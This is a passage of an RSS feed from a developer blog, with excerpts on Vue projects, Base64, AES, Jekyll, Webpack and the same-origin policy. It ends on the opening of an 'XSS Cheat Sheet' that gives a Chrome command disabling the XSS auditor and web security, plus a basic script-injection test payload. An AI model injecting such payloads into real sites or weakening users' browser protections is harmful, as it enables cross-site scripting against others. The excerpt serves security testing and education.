+&lt;li&gt;&lt;a href="https://github.com/danmademe/express-vue"&gt;express-vue&lt;/a&gt; - Simple server-side rendering of vue.js&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="5-auxiliary-tools"&gt;5. Auxiliary Tools&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://github.com/vue-play/vue-play"&gt;vue-play&lt;/a&gt; - A minimal framework for showcasing Vue components&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/MiCottOn/DejaVue"&gt;DejaVue&lt;/a&gt; - Vuejs visualization and stress testing&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/OYsun/vscode-VueHelper"&gt;vscode-VueHelper&lt;/a&gt; - Currently the best Vue code completion plugin for vscode&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/NetanelBasal/vue-generate-component"&gt;vue-generate-component&lt;/a&gt; - A CLI tool that makes generating Vue js components easy&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="6-example-applications"&gt;6. Example Applications&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://github.com/phanan/koel"&gt;koel&lt;/a&gt; - A web-based personal audio streaming service&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/pagekit/pagekit"&gt;pagekit&lt;/a&gt; - A lightweight CMS site-building system&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/lin-xin/vue-manage-system"&gt;vue-manage-system&lt;/a&gt; - An admin management system solution&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/Vuedo/vuedo"&gt;vuedo&lt;/a&gt; - A blog platform&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/jackhutu/jackblog-vue"&gt;jackblog-vue&lt;/a&gt; - A personal blog system&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/jcc/blog"&gt;PJ Blog&lt;/a&gt; - An open-source blog&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/lzxb/vue-cnode"&gt;vue-cnode&lt;/a&gt; - A rewrite of the cnode community in Vue&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/ericjjj/vms"&gt;vms&lt;/a&gt; - A vuejs2 admin system&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/ycwalker/CMS-of-Blog"&gt;CMS-of-Blog&lt;/a&gt; - A blog content manager&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="7-demos"&gt;7. Demos&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://github.com/bailicangdu/vue2-elm"&gt;vue2-elm&lt;/a&gt; - A rewrite of the Ele.me webapp&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/shinygang/Vue-cnodejs"&gt;Vue-cnodejs&lt;/a&gt; - A Vue-based rewrite of the Cnodejs.org webapp&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/javaSwing/NeteaseCloudWebApp"&gt;NeteaseCloudWebApp&lt;/a&gt; - A close clone of the NetEase Cloud Music webapp&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/bailicangdu/vue2-happyfri"&gt;vue2-happyfri&lt;/a&gt; - A beginner practice project using vue2 and vuex&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/hilongjw/vue-zhihu-daily"&gt;vue-zhihu-daily&lt;/a&gt; - Zhihu Daily with Vuejs&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/lzxb/vue2-demo"&gt;vue2-demo&lt;/a&gt; - Builds a vue2 + vue-router + vuex development environment from scratch&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/useryangtao/vue-wechat"&gt;vue-wechat&lt;/a&gt; - Builds WeChat app interfaces with vue.js&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/liangxiaojuan/eleme"&gt;eleme&lt;/a&gt; - A close clone of the Ele.me app merchant details page&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/kenberkeley/vue-demo"&gt;vue-demo&lt;/a&gt; - A simple message board in Vue&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/lybenson/bilibili-vue"&gt;bilibili-vue&lt;/a&gt; - Full-stack development of the bilibili homepage&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/codecasts/spa-starter-kit"&gt;spa-starter-kit&lt;/a&gt; - A single-page application starter kit&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/SimonZhangITer/VueDemo_Sell_Eleme"&gt;VueDemo_Sell_Eleme&lt;/a&gt; - A Vue 2 close clone of the Ele.me food delivery platform&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/Sioxas/vue-music"&gt;vue-music&lt;/a&gt; - Vue music search and playback&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/jeneser/douban"&gt;douban&lt;/a&gt; - A polished Douban demo built on the full Vue stack&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/liangxiaojuan/vue-Meizi"&gt;vue-Meizi&lt;/a&gt; - A hands-on Vue project&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/zhengguorong/maizuo"&gt;maizuo&lt;/a&gt; - A vue/vuex/redux clone of Maizuo.com&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/zhaohaodang/vue-WeChat"&gt;vue-WeChat&lt;/a&gt; - A Vue 2 single-page app that closely clones the WeChat app&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/lavyun/vue-demo-kugou"&gt;vue-demo-kugou&lt;/a&gt; - A vuejs clone of the Kugou Music webapp&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/bailicangdu/vue2-manage"&gt;vue2-manage&lt;/a&gt; - An admin management system based on vue + element-ui&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/yatessss/zhihudaily-vue"&gt;zhihudaily-vue&lt;/a&gt; - A web version of Zhihu Daily&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/ShanaMaid/vue-163-music"&gt;vue-163-music&lt;/a&gt; - A Vue clone of the NetEase Cloud Music client&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/superman66/vue-axios-github"&gt;vue-axios-github&lt;/a&gt; - Login interception and logout functionality&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/jiakeqi/douban"&gt;douban&lt;/a&gt; - Mimics the Douban frontend&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/andylei18/vue-shopping"&gt;vue-shopping&lt;/a&gt; - A Mogujie mobile app&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/canfoo/vue2.0-taopiaopiao"&gt;vue2.0-taopiaopiao&lt;/a&gt; - Builds a Taopiaopiao page with vue2.0 and express&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/hzzly/xyy-vue"&gt;xyy-vue&lt;/a&gt; - A college student social platform&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/TIGERB/easy-vue"&gt;easy-vue&lt;/a&gt; - Builds a simple web app with Vue&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/superman66/vue2.x-douban"&gt;vue2.x-douban&lt;/a&gt; - A simple Douban movie webApp built with Vue 2&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/jiangqizheng/vue2-MiniQQ"&gt;vue2-MiniQQ&lt;/a&gt; - A Vue 2 single-page app mimicking mobile QQ&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/wendaosanshou/mi-by-vue"&gt;mi-by-vue&lt;/a&gt; - A VueJS clone of the Xiaomi official site&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/walleeeee/daily-zhihu"&gt;daily-zhihu&lt;/a&gt; - A Vue 2 single-page Zhihu Daily app&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/jiangjiu/vue-leancloud-blog"&gt;vue-leancloud-blog&lt;/a&gt; - A single-page application with fully separated front end and back end&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="8-references"&gt;8. References&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://github.com/opendigg/awesome-github-vue"&gt;https://github.com/opendigg/awesome-github-vue&lt;/a&gt;&lt;/li&gt;
+&lt;/ul&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>Tools</category><category>Components</category><category>Vuejs</category><category>Reposted</category></item><item><title>Base64 Encoding</title><link>https://www.chenshaowen.com/en/blog/base64-code.html</link><pubDate>Wed, 02 Aug 2017 17:00:31 +0000</pubDate><atom:modified>Wed, 02 Aug 2017 17:00:31 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/base64-code.html</guid><description>&lt;h2 id="1-application-scenarios"&gt;1. Application Scenarios&lt;/h2&gt;
+&lt;h3 id="11-mail"&gt;1.1 Mail&lt;/h3&gt;
+&lt;p&gt;RFC821 requires that email content be ASCII. When a message contains other non-ASCII characters or binary data, Content-Transfer-Encoding is needed, and Base64 is one such method.&lt;/p&gt;
+&lt;h3 id="12-url"&gt;1.2 URL&lt;/h3&gt;
+&lt;p&gt;Some applications need to put binary data into a URL, but URLs only allow a specific set of ASCII characters. This also calls for Base64 encoding. Of course, this only encodes the data itself; the encoded data may contain + and /, so when it is actually placed into a URL it still needs URL-Encoding to become the %XX form.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>Encoding</category><category>Data</category><category>Base64</category><category>R&amp;D</category></item><item><title>Using Custom Fonts on a Page</title><link>https://www.chenshaowen.com/en/blog/page-uses-a-custom-font.html</link><pubDate>Tue, 01 Aug 2017 19:30:47 +0000</pubDate><atom:modified>Tue, 01 Aug 2017 19:30:47 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/page-uses-a-custom-font.html</guid><description>&lt;h2 id="1-font-family"&gt;1. Font-family&lt;/h2&gt;
+&lt;p&gt;The fonts you can use on a web page are limited to the handful of fonts already installed on the PC the browser is running on.&lt;/p&gt;
+&lt;p&gt;Windows operating system, Chinese fonts:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;SimHei (Hei)&lt;/li&gt;
+&lt;li&gt;SimSun (Song)&lt;/li&gt;
+&lt;li&gt;NSimSun (New Song)&lt;/li&gt;
+&lt;li&gt;FangSong (FangSong)&lt;/li&gt;
+&lt;li&gt;KaiTi (Kai)&lt;/li&gt;
+&lt;li&gt;FangSongGB2312 (FangSong GB2312)&lt;/li&gt;
+&lt;li&gt;KaiTiGB2312 (Kai GB2312)&lt;/li&gt;
+&lt;li&gt;Microsoft YaHei&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;OS X operating system, Chinese fonts:&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>CSS</category><category>R&amp;D</category><category>Fonts</category><category>Learning</category></item><item><title>Frontend-Backend Symmetric Encrypted Transmission - AES</title><link>https://www.chenshaowen.com/en/blog/symmetric-encrypted-transmission-of-aes.html</link><pubDate>Wed, 26 Jul 2017 18:52:18 +0000</pubDate><atom:modified>Wed, 26 Jul 2017 18:52:18 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/symmetric-encrypted-transmission-of-aes.html</guid><description>&lt;h2 id="1-basic-concepts"&gt;1. Basic Concepts&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;Symmetric encryption:&lt;br /&gt;
+Symmetric encryption is an encryption method that uses a single-key cryptosystem, in which the same key is used both to encrypt and to decrypt the information. Because it is fast, it is often used to encrypt the transmission of large amounts of data.&lt;/li&gt;
+&lt;li&gt;DES (Data Encryption Standard):&lt;br /&gt;
+The key length of DES is 56 bits, and the theoretical security strength of the algorithm is \( 2^{56} \). As computer processing power has increased, DES can no longer provide sufficient security.&lt;/li&gt;
+&lt;li&gt;AES (Advanced Encryption Standard):&lt;br /&gt;
+In January 1997, the U.S. National Institute of Standards and Technology began soliciting proposals for an Advanced Encryption Standard, and drew responses from many scholars. After rounds of screening and performance testing, the Rijndael algorithm was finally selected. The algorithm was designed by the Belgian cryptographers Joan Daemen and Vincent Rijmen.&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="2-basic-principles"&gt;2. Basic Principles&lt;/h2&gt;
+&lt;p&gt;Below is an animated diagram of the encryption process.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Security</category><category>Frontend</category><category>Backend</category><category>Encryption</category><category>R&amp;D</category></item><item><title>Jekyll Search Options</title><link>https://www.chenshaowen.com/en/blog/jekyll-search-option.html</link><pubDate>Thu, 13 Jul 2017 19:24:52 +0000</pubDate><atom:modified>Thu, 13 Jul 2017 19:24:52 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/jekyll-search-option.html</guid><description>&lt;p&gt;Introduction: Jekyll is a static HTML generation tool. Our documentation system is deployed with Jekyll, which ultimately converts Markdown into HTML files for output.&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;The search requirement is: given a keyword, match it against a document&amp;rsquo;s title or content and list the matching documents.&lt;/strong&gt;&lt;/p&gt;
+&lt;h2 id="1-option-one-simple-jekyll-search"&gt;1. Option One: Simple-Jekyll-Search&lt;/h2&gt;
+&lt;p&gt;Reference: &lt;a href="https://github.com/christian-fei/Simple-Jekyll-Search"&gt;https://github.com/christian-fei/Simple-Jekyll-Search&lt;/a&gt;&lt;/p&gt;
+&lt;p&gt;Search scope: article titles&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Jekyll</category><category>Blog</category><category>Solutions</category><category>Data</category><category>Search</category><category>Frontend</category></item><item><title>Vue + Webpack Development</title><link>https://www.chenshaowen.com/en/blog/101-of-vue-and-webpack-project.html</link><pubDate>Wed, 12 Jul 2017 17:26:29 +0000</pubDate><atom:modified>Wed, 12 Jul 2017 17:26:29 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/101-of-vue-and-webpack-project.html</guid><description>&lt;h2 id="1-initializing-the-project"&gt;1, Initializing the Project&lt;/h2&gt;
+&lt;p&gt;vue-cli is the official project scaffold released by Vue; using vue-cli, you can quickly create a Vue + Webpack project.&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt; 1
+&lt;/span&gt;&lt;span class="lnt"&gt; 2
+&lt;/span&gt;&lt;span class="lnt"&gt; 3
+&lt;/span&gt;&lt;span class="lnt"&gt; 4
+&lt;/span&gt;&lt;span class="lnt"&gt; 5
+&lt;/span&gt;&lt;span class="lnt"&gt; 6
+&lt;/span&gt;&lt;span class="lnt"&gt; 7
+&lt;/span&gt;&lt;span class="lnt"&gt; 8
+&lt;/span&gt;&lt;span class="lnt"&gt; 9
+&lt;/span&gt;&lt;span class="lnt"&gt;10
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-Bash" data-lang="Bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;npm install -g vue-cli
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# Install vue-cli globally&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;vue init webpack myproject
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# Create a vue project; when it runs, it prompts for information about the project&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;cd&lt;/span&gt; myproject
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# Enter the project&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;npm install
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# Install the dependency packages; a new node_modules folder is created and the packages are installed there&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;npm run dev
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# Run locally, by default at http://localhost:8080, starting the service&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;h2 id="2-directory-structure"&gt;2, Directory Structure&lt;/h2&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt; 1
+&lt;/span&gt;&lt;span class="lnt"&gt; 2
+&lt;/span&gt;&lt;span class="lnt"&gt; 3
+&lt;/span&gt;&lt;span class="lnt"&gt; 4
+&lt;/span&gt;&lt;span class="lnt"&gt; 5
+&lt;/span&gt;&lt;span class="lnt"&gt; 6
+&lt;/span&gt;&lt;span class="lnt"&gt; 7
+&lt;/span&gt;&lt;span class="lnt"&gt; 8
+&lt;/span&gt;&lt;span class="lnt"&gt; 9
+&lt;/span&gt;&lt;span class="lnt"&gt;10
+&lt;/span&gt;&lt;span class="lnt"&gt;11
+&lt;/span&gt;&lt;span class="lnt"&gt;12
+&lt;/span&gt;&lt;span class="lnt"&gt;13
+&lt;/span&gt;&lt;span class="lnt"&gt;14
+&lt;/span&gt;&lt;span class="lnt"&gt;15
+&lt;/span&gt;&lt;span class="lnt"&gt;16
+&lt;/span&gt;&lt;span class="lnt"&gt;17
+&lt;/span&gt;&lt;span class="lnt"&gt;18
+&lt;/span&gt;&lt;span class="lnt"&gt;19
+&lt;/span&gt;&lt;span class="lnt"&gt;20
+&lt;/span&gt;&lt;span class="lnt"&gt;21
+&lt;/span&gt;&lt;span class="lnt"&gt;22
+&lt;/span&gt;&lt;span class="lnt"&gt;23
+&lt;/span&gt;&lt;span class="lnt"&gt;24
+&lt;/span&gt;&lt;span class="lnt"&gt;25
+&lt;/span&gt;&lt;span class="lnt"&gt;26
+&lt;/span&gt;&lt;span class="lnt"&gt;27
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;|--build //folder for webpack-related code
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--build.js //build code for the production environment
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--check-version.js //checks node, npm and other versions
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--dev-client.js //hot-reload related code
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--dev-server.js //local server
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--utils.js //build utilities
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--vue-loader.conf.js //vue loader
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--webpack.base.conf.js //basic webpack configuration
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--webpack.dev.conf.js //webpack development environment configuration
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--webpack.test.conf.js //webpack test environment configuration
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--webpack.prod.conf.js //webpack production environment configuration
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;|--config //project development environment configuration
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--index.js //basic project configuration
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--dev.env.js //development environment variables
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--test.env.js //test environment variables
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--prod.env.js //production environment variables
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;|--src //project source code directory
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--assets //assets directory
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--components //components directory
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--router //router directory
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--APP.vue //page entry file
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;| |--main.js //program entry file, loads the various common components
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;|--static //static file directory, e.g. css, images and other static files
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;|--index.html //entry file
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;|--test //unit test file directory
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;|--package.json //basic project information
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;|--README.md //project description
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;h2 id="3-adding-a-page"&gt;3, Adding a Page&lt;/h2&gt;
+&lt;p&gt;The development workflow is illustrated below with an example of adding a page.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>Tools</category><category>Vue</category><category>Webpack</category><category>R&amp;D</category></item><item><title>ECMAScript 6 Primer</title><link>https://www.chenshaowen.com/en/blog/book/the-101-of-ecma-script.html</link><pubDate>Tue, 27 Jun 2017 20:05:01 +0000</pubDate><atom:modified>Tue, 27 Jun 2017 20:05:01 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/book/the-101-of-ecma-script.html</guid><description>&lt;p&gt;Author: Ruan Yifeng&lt;/p&gt;
+&lt;p&gt;Publisher: Publishing House of Electronics Industry&lt;/p&gt;
+&lt;p&gt;Publication year: 2014-8-1&lt;/p&gt;
+&lt;p&gt;ISBN: 9787121238369&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://www.chenshaowen.com/blog/images/2017/06/ecmascript6.jpg" alt=""&gt;&lt;/p&gt;
+&lt;p&gt;&lt;a href="http://es6.ruanyifeng.com/"&gt;E-book&lt;/a&gt;&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Books</category><category>JavaScript</category><category>Frontend</category><category>Learning</category></item><item><title>Frontend-Backend Separation - Mock Data</title><link>https://www.chenshaowen.com/en/blog/mock-server.html</link><pubDate>Fri, 16 Jun 2017 21:10:54 +0000</pubDate><atom:modified>Fri, 16 Jun 2017 21:10:54 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/mock-server.html</guid><description>&lt;blockquote&gt;
+&lt;p&gt;In frontend-backend separated development, when the backend API is not finished, the frontend cannot continue debugging. So that frontend and backend can develop in parallel, the frontend needs a set of API interface environments — this is the Mock API. The diagram below lays out the development flow nicely. Without a Mock data step, frontend-backend integration takes up a great deal of time.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>Backend</category><category>Mock</category><category>R&amp;D</category></item><item><title>Same-Origin Policy and Cross-Origin Access</title><link>https://www.chenshaowen.com/en/blog/same-origin-policy.html</link><pubDate>Tue, 13 Jun 2017 17:19:03 +0000</pubDate><atom:modified>Tue, 13 Jun 2017 17:19:03 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/same-origin-policy.html</guid><description>&lt;h2 id="1-same-origin-policy"&gt;1. Same-Origin Policy&lt;/h2&gt;
+&lt;p&gt;The same-origin policy is the cornerstone of browser security.&lt;br /&gt;
+The definition of same-origin covers three aspects:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;Same protocol&lt;/li&gt;
+&lt;li&gt;Same domain&lt;/li&gt;
+&lt;li&gt;Same port&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;Scope of the restrictions:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;Cookie, LocalStorage, and IndexDB cannot be read&lt;/li&gt;
+&lt;li&gt;The DOM cannot be obtained&lt;/li&gt;
+&lt;li&gt;AJAX requests cannot be sent&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;Simply put, two URLs whose protocol, domain, and port differ in any way are not allowed to communicate with each other, and the scope covers reading each other&amp;rsquo;s cookies and DOM and sending AJAX requests.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>Network</category><category>Security</category><category>R&amp;D</category><category>CORS</category><category>Learning</category><category>Browser</category></item><item><title>Interactive Data Visualization for the Web</title><link>https://www.chenshaowen.com/en/blog/book/interactive-data-visualization-for-the-web.html</link><pubDate>Fri, 26 May 2017 19:06:09 +0000</pubDate><atom:modified>Fri, 26 May 2017 19:06:09 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/book/interactive-data-visualization-for-the-web.html</guid><description>&lt;p&gt;Subtitle: Using D3 to Build Interactive Charts&lt;/p&gt;
+&lt;p&gt;Original title: Interactive Data Visualization for the Web&lt;/p&gt;
+&lt;p&gt;Author: [US] Scott Murray&lt;/p&gt;
+&lt;p&gt;Translator: Li Songfeng&lt;/p&gt;
+&lt;p&gt;Publisher: Posts &amp;amp; Telecom Press&lt;/p&gt;
+&lt;p&gt;Publication year: 2013-6&lt;/p&gt;
+&lt;p&gt;ISBN: 9787115320117&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://www.chenshaowen.com/blog/images/2017/05/interactive-data-visualization-for-the-web-logo.jpg" alt=""&gt;&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Books</category><category>Data</category><category>Frontend</category><category>Visualization</category><category>D3</category><category>R&amp;D</category></item><item><title>XSS Cheat Sheet</title><link>https://www.chenshaowen.com/en/blog/xss-cheat-sheet.html</link><pubDate>Sat, 20 May 2017 09:12:31 +0000</pubDate><atom:modified>Sat, 20 May 2017 09:12:31 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/xss-cheat-sheet.html</guid><description>&lt;blockquote&gt;
+&lt;p&gt;If you use the Chrome browser to test XSS vectors, disable the browser&amp;rsquo;s XSS interception first. First, close all Chrome browser processes, then run:&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;chrome.exe -args --disable-xss-auditor --args --disable-web-security
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Enter non-web-safe mode.&lt;/p&gt;
+&lt;h2 id="1-injecting-htmljavascript-with-the--tags"&gt;1. Injecting HTML/JavaScript with the &amp;lt;&amp;gt; tags&lt;/h2&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-javascript" data-lang="javascript"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="o"&gt;&amp;lt;&lt;/span&gt;&lt;span class="nx"&gt;script&lt;/span&gt;&lt;span class="o"&gt;&amp;gt;&lt;/span&gt;&lt;span class="nx"&gt;alert&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;XSS&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt;&lt;span class="o"&gt;&amp;lt;&lt;/span&gt;&lt;span class="err"&gt;/script&amp;gt;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
